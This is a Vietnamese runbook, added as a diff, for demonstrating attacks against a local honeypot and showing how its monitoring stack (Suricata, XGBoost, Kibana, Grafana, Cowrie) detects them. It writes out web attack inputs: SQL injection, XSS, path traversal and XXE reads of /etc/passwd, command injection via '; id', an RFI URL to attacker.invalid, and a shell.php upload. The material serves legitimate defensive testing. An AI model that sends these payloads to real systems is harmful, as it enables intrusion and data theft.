@@ -1,0 +1,545 @@
+KỊCH BẢN DEMO TẤN CÔNG VÀ GIÁM SÁT TOÀN HỆ THỐNG HONEYPOT
+================================================================
+
+MỤC TIÊU
+--------
+
+Tài liệu này dùng để tự thực hiện từng kịch bản tấn công trong buổi demo và
+đối chiếu kết quả trên từng thành phần giám sát.
+
+Phạm vi bắt buộc:
+- Chỉ thực hiện với Web Honeypot local http://127.0.0.1:8088 hoặc LAN Edge
+  http://<IP-LAN-MÁY-HONEYPOT>:8080 trên mạng bạn sở hữu/được cấp phép.
+- Chỉ thực hiện SSH với 127.0.0.1:2222.
+- Không thay target bằng IP, hostname hoặc website ngoài mạng lab được cấp phép.
+- Không chạy thử tải, DDoS, malware hoặc lệnh phá hoại.
+- Các payload được Honeypot mô phỏng/cách ly; chúng không được thực thi trên host.
+- run.bat không tự sinh traffic. Chỉ các lệnh bạn chủ động chạy dưới đây mới tạo sự kiện.
+
+
+1. MỖI THÀNH PHẦN SẼ CHỨNG MINH ĐIỀU GÌ
+---------------------------------------
+
+1. Web Honeypot Flask, Part 2
+   Tiếp nhận tương tác mồi, nhận diện ngữ nghĩa 11 loại hành vi Web và ghi event.
+
+2. Management API, PostgreSQL và Redis, Part 3
+   Forwarder đưa event từ Web/SSH/IDS vào API; PostgreSQL lưu sự kiện và Redis
+   cache dữ liệu thống kê.
+
+3. Dashboard React, Part 4
+   Hiển thị loại tấn công, mức độ, nguồn, endpoint, payload, SSH và kết quả mạng/AI.
+
+4. Suricata, Part 5
+   Quan sát packet trên cổng Honeypot 8088 và 2222, sau đó phát cảnh báo theo SID.
+   Đây là lớp phát hiện theo chữ ký mạng.
+
+5. XGBoost, Part 1 kết hợp Part 5
+   Tổng hợp một flow thành đúng 46 đặc trưng CICIoT2023 rồi phân loại một trong
+   7 lớp: Benign, BruteForce, DDoS, DoS, Mirai, Recon hoặc Spoofing.
+
+   Lưu ý: XGBoost không phải bộ phân loại SQL Injection/XSS. Một request SQLi vẫn
+   có thể được XGBoost đánh giá Benign vì hành vi flow không giống tấn công mạng
+   trong tập CICIoT2023. Loại SQLi/XSS do Flask và Suricata xác định.
+
+6. Prometheus và Grafana
+   Giám sát tình trạng Part 3 API, tổng event tiếp nhận, request rate và độ trễ.
+   Grafana không dùng để xem payload hoặc tên từng loại tấn công.
+
+7. Filebeat, Elasticsearch và Kibana
+   Thu thập và lập chỉ mục log thô của Nginx, container, Suricata và Cowrie;
+   dùng để tìm kiếm, lọc và điều tra sự kiện.
+
+8. Cowrie SSH Honeypot
+   Cung cấp SSH shell giả, ghi lại phiên, username, đăng nhập và câu lệnh.
+
+
+2. KHỞI ĐỘNG VÀ BỐ TRÍ MÀN HÌNH
+-------------------------------
+
+Mở PowerShell tại thư mục gốc project và chạy:
+
+    .\run.bat
+
+run.bat sẽ khởi động core, Grafana, Elastic/Kibana và cửa sổ Suricata + XGBoost.
+Giữ cửa sổ sensor mở trong suốt buổi demo.
+
+Trước khi demo, tạo một user Keycloak có email đã xác nhận và realm role
+honeypot-analyst theo KEYCLOAK_RBAC.md. Dùng cùng tài khoản này để đăng nhập
+Dashboard, Grafana và Kibana. Nếu cần mở trực tiếp Prometheus, đổi sang user có
+role honeypot-operator hoặc honeypot-admin.
+
+Mở bốn màn hình sau:
+
+    Web Honeypot:
+    http://127.0.0.1:8088/
+
+    Web Honeypot từ máy kiểm thử cùng LAN:
+    http://192.168.52.1:8080/
+
+    Dashboard phân tích:
+    http://127.0.0.1:8088/dashboard/
+
+    Grafana:
+    http://127.0.0.1:3000/d/honeypot-operations/honeypot-operations
+
+    Kibana:
+    http://127.0.0.1:5601/app/dashboards#/view/honeypot-overview
+
+    Prometheus (operator/admin):
+    http://127.0.0.1:9090/
+
+Mở thêm một PowerShell để chạy kịch bản:
+
+    cd .\part_08_DOCKER_DEPLOYMENT
+    $BaseUrl = "http://127.0.0.1:8088"
+    $DemoHeaders = @{ "User-Agent" = "Honeypot-Manual-Demo/1.0" }
+
+Trên máy kiểm thử cùng LAN, đặt BaseUrl thành URL được run.bat in ra, hiện tại:
+
+    $BaseUrl = "http://192.168.52.1:8080"
+
+Dashboard/Grafana/Kibana vẫn chỉ mở trên máy chạy Honeypot; quan sát chúng tại
+máy quản trị sau khi thực hiện request từ máy kiểm thử.
+
+Thời gian cập nhật dự kiến:
+- Dashboard chính: khoảng 3 giây.
+- Grafana và Kibana: khoảng 5 giây.
+- XGBoost: thường 8-12 giây sau khi flow ngừng hoạt động.
+
+
+3. BẢNG ÁNH XẠ NHANH
+--------------------
+
+Kịch bản                 Dashboard label                  Suricata
+SQL Injection            sql_injection                    SID 9900001
+Weak credentials         weak_credentials                 Không có SID riêng
+Brute force              brute_force                      SID 9900008
+Reflected XSS            reflected_xss                    SID 9900002
+Stored XSS               stored_xss                       SID 9900010
+Path traversal           path_traversal                   SID 9900003
+IDOR                     idor                             SID 9900009
+Remote File Inclusion    remote_file_inclusion            SID 9900006
+Executable upload        unrestricted_file_upload         SID 9900007
+Command injection        command_injection                SID 9900004
+XXE                      xxe                              SID 9900005
+SSH login/command        ssh_login_attempt/ssh_command    Cowrie event
+
+Với mọi kịch bản Web:
+- Grafana: counter "Sự kiện đã tiếp nhận" tăng; request rate có thể dao động.
+- Kibana: có thể tìm URI trong trường message của log Nginx hoặc tìm chuỗi
+  Honeypot-Manual-Demo/1.0.
+- XGBoost: sinh một network flow có 46 feature; nhãn AI không bắt buộc trùng tên
+  loại tấn công Web.
+
+
+4. KỊCH BẢN 1: SQL INJECTION
+----------------------------
+
+Thực hiện:
+
+    Invoke-WebRequest -UseBasicParsing -Method POST `
+      -Uri "$BaseUrl/auth/login" `
+      -Headers $DemoHeaders `
+      -Body @{ username = "admin' OR '1'='1' --"; password = "demo-only" }
+
+Kết quả tại Honeypot:
+- Trang tài khoản mồi được trả về.
+- Không có câu SQL thật nào được thực thi.
+
+Quan sát:
+- Dashboard: lọc vulnerability = sql_injection, severity = critical.
+- Chi tiết event: outcome = simulated_authentication_bypass.
+- Suricata: SID 9900001, HONEYPOT possible SQL injection.
+- Kibana KQL: uri : "*/auth/login*"
+
+
+5. KỊCH BẢN 2: ĐĂNG NHẬP BẰNG MẬT KHẨU YẾU
+------------------------------------------
+
+Thực hiện:
+
+    Invoke-WebRequest -UseBasicParsing -Method POST `
+      -Uri "$BaseUrl/auth/login" `
+      -Headers $DemoHeaders `
+      -Body @{ username = "congdan"; password = "123456" }
+
+Quan sát:
+- Dashboard: vulnerability = weak_credentials.
+- Chi tiết: outcome = simulated_account_access.
+- Suricata không có SID riêng cho đúng một cặp mật khẩu yếu.
+- Grafana vẫn tăng event ingested khi forwarder gửi event vào Part 3.
+
+
+6. KỊCH BẢN 3: BRUTE FORCE CÓ KIỂM SOÁT
+---------------------------------------
+
+Chỉ gửi 5 request để kích hoạt ngưỡng demo, không tăng số vòng lặp:
+
+    1..5 | ForEach-Object {
+      Invoke-WebRequest -UseBasicParsing -Method POST `
+        -Uri "$BaseUrl/auth/login" `
+        -Headers $DemoHeaders `
+        -Body @{ username = "guest"; password = "wrong-$($_)" } | Out-Null
+      Start-Sleep -Milliseconds 300
+    }
+
+Quan sát:
+- Dashboard: vulnerability = brute_force.
+- Signal: login:five_or_more_attempts_in_60s.
+- Suricata: SID 9900008 sau 5 request trong 60 giây.
+- Mục Mạng và AI: sau khi flow được đóng, xem label, confidence, packet count,
+  flow key và đủ 46 feature. AI có thể dự đoán BruteForce hoặc lớp khác tùy flow.
+- Grafana: request rate và tổng event tiếp nhận tăng.
+
+
+7. KỊCH BẢN 4: REFLECTED XSS
+----------------------------
+
+Thực hiện:
+
+    $Payload = [Uri]::EscapeDataString("<svg onload=document.body.dataset.xss=1>")
+    Invoke-WebRequest -UseBasicParsing `
+      -Uri "$BaseUrl/tra-cuu?q=$Payload" `
+      -Headers $DemoHeaders
+
+Quan sát:
+- Dashboard: vulnerability = reflected_xss.
+- Outcome = rendered_in_isolated_sandbox.
+- Suricata: SID 9900002, HONEYPOT reflected XSS payload.
+- Payload chỉ được hiển thị trong iframe sandbox của Honeypot.
+- Kibana KQL: uri : "*/tra-cuu*"
+
+
+8. KỊCH BẢN 5: STORED XSS
+-------------------------
+
+Thực hiện:
+
+    Invoke-WebRequest -UseBasicParsing -Method POST `
+      -Uri "$BaseUrl/gop-y" `
+      -Headers $DemoHeaders `
+      -Body @{ author = "demo-analyst"; body = "<script>document.body.dataset.demo='stored-xss'</script>" }
+
+Quan sát:
+- Dashboard: vulnerability = stored_xss.
+- Outcome = stored_and_rendered_only_in_isolated_sandbox.
+- Suricata: SID 9900010.
+- Nội dung chỉ được render trong vùng sandbox, không chạy trong Dashboard quản trị.
+- Kibana KQL: uri : "*/gop-y*"
+
+
+9. KỊCH BẢN 6: PATH TRAVERSAL
+-----------------------------
+
+Thực hiện:
+
+    $Payload = [Uri]::EscapeDataString("../../../../etc/passwd")
+    Invoke-WebRequest -UseBasicParsing `
+      -Uri "$BaseUrl/download?file=$Payload" `
+      -Headers $DemoHeaders
+
+Quan sát:
+- Response chỉ chứa tệp mồi có chuỗi portal:x:1001.
+- Dashboard: vulnerability = path_traversal, severity = critical.
+- Outcome = returned_decoy_file_without_filesystem_access.
+- Suricata: SID 9900003.
+- Kibana KQL: uri : "*/download*"
+
+
+10. KỊCH BẢN 7: IDOR
+--------------------
+
+Giả lập đổi trực tiếp ID hồ sơ sang bản ghi hạn chế:
+
+    Invoke-WebRequest -UseBasicParsing `
+      -Uri "$BaseUrl/ho-so/1003" `
+      -Headers $DemoHeaders
+
+Quan sát:
+- Trang trả về chuỗi mồi DECOY-SECRET-7F3A.
+- Dashboard: vulnerability = idor.
+- Signal = authorization:object_access_without_owner_check.
+- Suricata: SID 9900009.
+- Kibana KQL: uri : "*/ho-so/1003*"
+
+
+11. KỊCH BẢN 8: REMOTE FILE INCLUSION
+-------------------------------------
+
+attacker.invalid là domain dành cho demo; ứng dụng không phát request ra ngoài:
+
+    $Payload = [Uri]::EscapeDataString("https://attacker.invalid/module.txt")
+    Invoke-WebRequest -UseBasicParsing `
+      -Uri "$BaseUrl/tich-hop?url=$Payload" `
+      -Headers $DemoHeaders
+
+Quan sát:
+- Response chứa fixture mồi DECOY-RFI-4A21.
+- Dashboard: vulnerability = remote_file_inclusion, severity = critical.
+- Outcome = returned_fixture_without_outbound_network_request.
+- Suricata: SID 9900006.
+- Kibana KQL: uri : "*/tich-hop*"
+
+
+12. KỊCH BẢN 9: UPLOAD TỆP CÓ ĐUÔI THỰC THI
+--------------------------------------------
+
+Tạo một tệp văn bản vô hại nhưng đặt tên shell.php:
+
+    New-Item -ItemType Directory -Force .\report | Out-Null
+    Set-Content -Encoding utf8 .\report\demo-shell.php "<?php echo 'contained-demo'; ?>"
+    curl.exe -sS -i `
+      -H "User-Agent: Honeypot-Manual-Demo/1.0" `
+      -F "file=@.\report\demo-shell.php;filename=shell.php;type=application/octet-stream" `
+      "$BaseUrl/upload"
+
+Quan sát:
+- Tệp được đổi tên thành UUID.bin và lưu trong quarantine không thực thi.
+- Dashboard: vulnerability = unrestricted_file_upload, severity = critical.
+- Signal = upload:server_executable_extension.
+- Outcome = accepted_into_non_executable_quarantine.
+- Suricata: SID 9900007.
+- Kibana KQL: uri : "*/upload*"
+
+Xóa tệp nguồn demo sau khi hoàn tất:
+
+    Remove-Item .\report\demo-shell.php
+
+
+13. KỊCH BẢN 10: COMMAND INJECTION
+----------------------------------
+
+Thực hiện:
+
+    $Payload = [Uri]::EscapeDataString("127.0.0.1; id")
+    Invoke-WebRequest -UseBasicParsing `
+      -Uri "$BaseUrl/diagnostics?host=$Payload" `
+      -Headers $DemoHeaders
+
+Quan sát:
+- Response trả output mồi uid=33(www-data); không có process hệ điều hành được chạy.
+- Dashboard: vulnerability = command_injection, severity = critical.
+- Outcome = returned_decoy_shell_output_without_process_execution.
+- Suricata: SID 9900004.
+- Kibana KQL: uri : "*/diagnostics*"
+
+
+14. KỊCH BẢN 11: XXE
+--------------------
+
+Thực hiện:
+
+    $Xml = "<!DOCTYPE x [<!ENTITY e SYSTEM 'file:///etc/passwd'>]><x>&e;</x>"
+    Invoke-WebRequest -UseBasicParsing -Method POST `
+      -Uri "$BaseUrl/xml/import" `
+      -Headers $DemoHeaders `
+      -Body @{ xml = $Xml }
+
+Quan sát:
+- Response trả dữ liệu mồi portal:x:1001; không đọc file thật.
+- Dashboard: vulnerability = xxe, severity = critical.
+- Outcome = returned_decoy_entity_without_parsing_external_resource.
+- Suricata: SID 9900005.
+- Kibana KQL: uri : "*/xml/import*"
+
+
+15. KỊCH BẢN 12: SSH HONEYPOT COWRIE
+------------------------------------
+
+15.1. Tạo một lần đăng nhập thất bại
+
+    ssh -p 2222 invalid-user@127.0.0.1
+
+Nhập một mật khẩu giả bất kỳ, sau đó nhấn Ctrl+C khi bị từ chối.
+Không nhập mật khẩu thật của bạn.
+
+15.2. Đăng nhập vào shell mồi
+
+    ssh -p 2222 admin@127.0.0.1
+
+Nếu được hỏi host key, nhập yes. Mật khẩu mồi:
+
+    admin123
+
+Trong shell giả, nhập lần lượt:
+
+    whoami
+    uname -a
+    pwd
+    ls -la
+    exit
+
+Quan sát:
+- Dashboard, mục Theo dõi SSH: login attempt, session và command.
+- Sensor = ssh-honeypot-01.
+- Các vulnerability có thể gồm ssh_login_attempt, weak_credentials, ssh_command.
+- Kibana KQL đăng nhập: eventid : ("cowrie.login.failed" or "cowrie.login.success")
+- Kibana KQL câu lệnh: eventid : "cowrie.command.input"
+- Suricata/XGBoost vẫn quan sát flow TCP 2222, nhưng nội dung phiên chi tiết do Cowrie cung cấp.
+
+
+16. CÁCH TRÌNH BÀY DASHBOARD CHÍNH
+----------------------------------
+
+URL:
+    http://127.0.0.1:8088/dashboard/
+
+Trình tự:
+1. Chọn khoảng thời gian 24 giờ.
+2. Trình bày tổng event, event tấn công, nguồn và mức độ.
+3. Trình bày biểu đồ theo thời gian và phân bố loại tấn công.
+4. Trình bày Top nguồn và Top endpoint.
+5. Lọc event_type = attack.
+6. Mở một event để chỉ ra sensor, source IP, path, signal, outcome và payload.
+7. Sang mục Theo dõi SSH để chỉ ra login và command Cowrie.
+8. Sang mục Mạng và AI để chỉ ra Suricata alert và flow XGBoost.
+
+Kết quả mong đợi:
+- 11 nhãn Web trong bảng ánh xạ xuất hiện sau khi chạy đủ kịch bản.
+- Event SSH xuất hiện sau khi tương tác Cowrie.
+- Biểu đồ tự cập nhật; không cần reset trang.
+
+
+17. CÁCH TRÌNH BÀY SURICATA VÀ XGBOOST
+--------------------------------------
+
+Xem cảnh báo Suricata Windows gần nhất:
+
+    Get-Content ..\part_05_IDS_ML_DETECTION\runtime\suricata-windows\eve.json -Tail 300 |
+      Select-String '"event_type":"alert"|9900001|9900002|9900003|9900004|9900005|9900006|9900007|9900008|9900009|9900010'
+
+Nếu JSON có khoảng trắng khác nhau, chỉ tìm SID:
+
+    Get-Content ..\part_05_IDS_ML_DETECTION\runtime\suricata-windows\eve.json -Tail 300 |
+      Select-String '990000'
+
+Trên Dashboard, mục Mạng và AI, mở một flow và trình bày:
+- Nguồn windows_live_flow.
+- Model XGBoost.
+- Nhãn và confidence.
+- Số packet forward/reverse.
+- Flow duration và IAT.
+- Signal features:ciciot2023:46.
+- Probability của 7 lớp.
+
+Không khẳng định nhãn AI phải trùng với SQLi/XSS. Hai lớp giải quyết hai bài toán khác nhau:
+- Suricata/Flask: tấn công Web cụ thể.
+- XGBoost: hành vi thống kê của flow mạng.
+
+
+18. CÁCH TRÌNH BÀY GRAFANA
+--------------------------
+
+URL:
+    http://127.0.0.1:3000/d/honeypot-operations/honeypot-operations
+
+Chọn Last 15 minutes và chỉ ra:
+1. Trạng thái Part 3 API = ĐANG HOẠT ĐỘNG.
+2. Sự kiện đã tiếp nhận tăng sau các kịch bản.
+3. Tốc độ request hiện tại tăng rồi giảm tự nhiên.
+4. Request API theo route thể hiện hoạt động của forwarder và Dashboard.
+5. Độ trễ p95 thể hiện hiệu năng xử lý API.
+
+Grafana không hiển thị payload SQLi hoặc câu lệnh SSH. Đó là nhiệm vụ của
+Dashboard chính và Kibana.
+
+Kiểm tra khi Grafana không có dữ liệu:
+
+    Invoke-WebRequest -UseBasicParsing http://127.0.0.1:9090/ping
+    docker compose logs --tail=100 prometheus grafana part3-api
+
+
+19. CÁCH TRÌNH BÀY ELASTIC/KIBANA
+---------------------------------
+
+URL:
+    http://127.0.0.1:5601/app/dashboards#/view/honeypot-overview
+
+Chọn Last 24 hours. Dùng các KQL sau:
+
+Tìm toàn bộ traffic Web do tài liệu này tạo trong log Nginx:
+
+    "Honeypot-Manual-Demo/1.0"
+
+Tìm các endpoint Web tấn công:
+
+    message : ("*/auth/login*" or "*/tra-cuu*" or "*/gop-y*" or "*/download*" or "*/ho-so/1003*" or "*/tich-hop*" or "*/upload*" or "*/diagnostics*" or "*/xml/import*")
+
+Chỉ xem Suricata:
+
+    event.dataset : "suricata.eve"
+
+Trên Windows, run.bat chạy Suricata native nên nguồn kiểm tra chính là eve.json
+và mục Mạng và AI trên Dashboard. Bộ lọc suricata.eve trong Kibana áp dụng khi
+Suricata chạy bằng profile network trên Linux hoặc EVE được mount cho Filebeat.
+
+Chỉ xem SSH Cowrie:
+
+    event.dataset : "cowrie.ssh"
+
+Đăng nhập SSH thành công/thất bại:
+
+    eventid : ("cowrie.login.failed" or "cowrie.login.success")
+
+Câu lệnh SSH:
+
+    eventid : "cowrie.command.input"
+
+Kibana dùng để chứng minh chuỗi thời gian và log thô: thời điểm, URI, status,
+source IP, container, Suricata SID, Cowrie session và command.
+
+
+20. KIỂM TRA PART 3, POSTGRESQL VÀ REDIS
+---------------------------------------
+
+Đọc thống kê Part 3 bằng analyst API key:
+
+    $AnalystKey = (Get-Content -Raw .\secrets\part3_analyst_api_key.txt).Trim()
+    $Headers = @{ "X-API-Key" = $AnalystKey }
+    Invoke-RestMethod -Headers $Headers "$BaseUrl/api/v1/stats/summary?hours=24"
+
+Đọc các event tấn công gần nhất:
+
+    Invoke-RestMethod -Headers $Headers "$BaseUrl/api/v1/events?event_type=attack&limit=50"
+
+Kiểm tra Redis đã có cache thống kê:
+
+    docker compose exec -T redis sh -c 'export REDISCLI_AUTH=$(cat /run/secrets/redis_password); redis-cli --scan --pattern "summary:*"'
+
+PostgreSQL là nơi lưu event lâu dài; không cần publish cổng database ra host để demo.
+
+
+21. LUỒNG END-TO-END ĐỂ THUYẾT TRÌNH
+------------------------------------
+
+Web:
+Người demo -> Nginx/ModSecurity DetectionOnly -> Flask Honeypot -> SQLite mồi
+-> Part 2 forwarder -> FastAPI Part 3 -> PostgreSQL/Redis -> Dashboard.
+
+Mạng:
+Traffic 8088/2222 -> Npcap/Suricata -> SID alert -> Part 3 -> Dashboard.
+Traffic 8088/2222 -> flow aggregator 46 feature -> XGBoost -> Part 3 -> Dashboard.
+
+Log:
+Nginx/container/Suricata/Cowrie -> Filebeat -> Elasticsearch -> Kibana.
+
+Vận hành:
+Part 3 /metrics -> Prometheus -> Grafana.
+
+SSH:
+Người demo -> 127.0.0.1:2222 -> HAProxy -> Cowrie shell giả
+-> Cowrie forwarder -> Part 3/Dashboard; đồng thời Filebeat -> Kibana.
+
+
+22. DỪNG HỆ THỐNG SAU BUỔI DEMO
+--------------------------------
+
+Đóng cửa sổ sensor hoặc nhấn Ctrl+C để dừng Suricata + XGBoost do run.bat mở.
+
+Sau đó chạy:
+
+    .\local-down.ps1
+
+Không dùng docker compose down -v nếu vẫn muốn giữ PostgreSQL, Elasticsearch,
+Grafana, log và dữ liệu phục vụ báo cáo.
